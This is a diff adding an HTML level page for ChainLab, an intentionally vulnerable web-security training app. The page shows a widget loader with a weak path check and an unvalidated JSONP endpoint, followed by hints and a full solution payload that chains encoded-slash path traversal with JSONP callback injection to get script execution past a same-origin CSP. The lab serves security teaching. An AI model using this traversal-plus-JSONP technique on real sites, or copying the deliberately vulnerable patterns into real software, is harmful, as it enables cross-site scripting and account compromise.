@@ -1,0 +1,97 @@
+<!doctype html>
+<html lang="en">
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <meta name="robots" content="noindex">
+  <title>H2 · CSP + script gadget · ChainLab</title>
+  <link rel="stylesheet" href="/assets/styles.css">
+  <script type="module" src="/assets/hard2.js"></script>
+</head>
+<body>
+  <header class="topbar">
+    <a class="brand" href="/">ChainLab</a>
+    <nav aria-label="Levels">
+      <a href="/level1">1 · Traverse</a>
+      <a href="/level2">2 · Chain to XSS</a>
+      <a href="/level3">3 · Bypass</a>
+      <a href="/level4">4 · To ATO</a>
+      <a href="/level5">5 · Defended</a>
+      <a href="/cookies">6 · Cookies</a>
+      <a href="/cookies/defended">7 · Cookie fix</a>
+      <a href="/proxy">8 · Proxy</a>
+      <a href="/coop">9 · COOP</a>
+      <a href="/level10">10 · Redirect</a>
+      <a href="/hard" aria-current="page">Hard track</a>
+      <a href="/fixes">Fixes</a>
+    </nav>
+  </header>
+  <main>
+    <p class="kicker">Hardened H2 · CSP + same-origin script gadget</p>
+    <h1>Widget loader</h1>
+    <p class="lead">The page loads widget scripts from <code>/api/widgets/&lt;name&gt;</code> after checking the resolved path, and serves a strict CSP with <code>script-src 'self'</code>. A legacy internal JSONP endpoint returns JavaScript and reflects its <code>cb</code> parameter without validation. Turn the traversal into script execution.</p>
+
+    <section class="card" id="login-card" hidden>
+      <h2>Sign in</h2>
+      <p class="muted">Use <code>alice</code> / <code>alice</code>.</p>
+      <form id="login-form">
+        <div class="row">
+          <label>Username <input id="username" autocomplete="username"></label>
+          <label>Password <input id="password" type="password" autocomplete="current-password"></label>
+          <button id="login-submit" type="submit">Sign in</button>
+        </div>
+      </form>
+      <p id="login-status" class="status"></p>
+    </section>
+
+    <section class="card" id="tool" hidden>
+      <p id="account-line" class="muted"></p>
+      <div class="row">
+        <label>Widget name
+          <input id="widget" autocomplete="off" spellcheck="false" placeholder="welcome.js">
+        </label>
+        <button id="load-widget">Load widget</button>
+      </div>
+      <p id="widget-status" class="status"></p>
+      <p id="xss-banner" class="banner" hidden></p>
+    </section>
+
+    <section class="card">
+      <h2>Request log</h2>
+      <ol id="log" class="log"></ol>
+    </section>
+
+    <details class="card">
+      <summary>Review the loader and the policy</summary>
+      <pre class="code">const url = new URL(`/api/widgets/${name}`, location.origin);
+if (url.origin !== location.origin ||
+    !url.pathname.startsWith('/api/widgets/')) reject();
+const script = document.createElement('script');
+script.src = url.href;
+document.head.append(script);
+
+// Response header on this page:
+// Content-Security-Policy: script-src 'self'; object-src 'none'; ...</pre>
+      <p class="muted">CSP allows same-origin scripts. The JSONP endpoint is same-origin, so it is an allowed script source. Inline handlers would be blocked.</p>
+    </details>
+
+    <details class="card">
+      <summary>Hints</summary>
+      <ol>
+        <li>The widget path check has the same encoded-slash weakness as H1.</li>
+        <li>The legacy endpoint <code>/api/hard2/jsonp</code> returns <code>&lt;cb&gt;({"ok":true});</code> and does not validate the callback.</li>
+        <li>Make the callback run your own code and end with <code>//</code> to comment out the trailing call. The flag endpoint requires the signed-in session.</li>
+      </ol>
+    </details>
+
+    <details class="card">
+      <summary>Solution</summary>
+      <p>The callback can be this code, URL-encoded as <code>cb</code>:</p>
+      <pre class="code">(async()=>{const f=await (await fetch('/api/lab/flags/hard2')).json();const b=document.getElementById('xss-banner');b.hidden=false;b.textContent='Script executed — '+f.flag;})()//</pre>
+      <p>Full input (path traversal + encoded callback):</p>
+      <pre class="code">..%2f..%2fapi%2fhard2%2fjsonp?cb=(async()%3D%3E%7Bconst%20f%3Dawait%20(await%20fetch('%2Fapi%2Flab%2Fflags%2Fhard2')).json()%3Bconst%20b%3Ddocument.getElementById('xss-banner')%3Bb.hidden%3Dfalse%3Bb.textContent%3D'Script%20executed%20%E2%80%94%20'%2Bf.flag%3B%7D)()%2F%2F</pre>
+    </details>
+  </main>
+  <footer class="lab-footer">ChainLab is an intentionally vulnerable training app. Keep it on localhost; never expose it to a network you do not control.</footer>
+</body>
+</html>
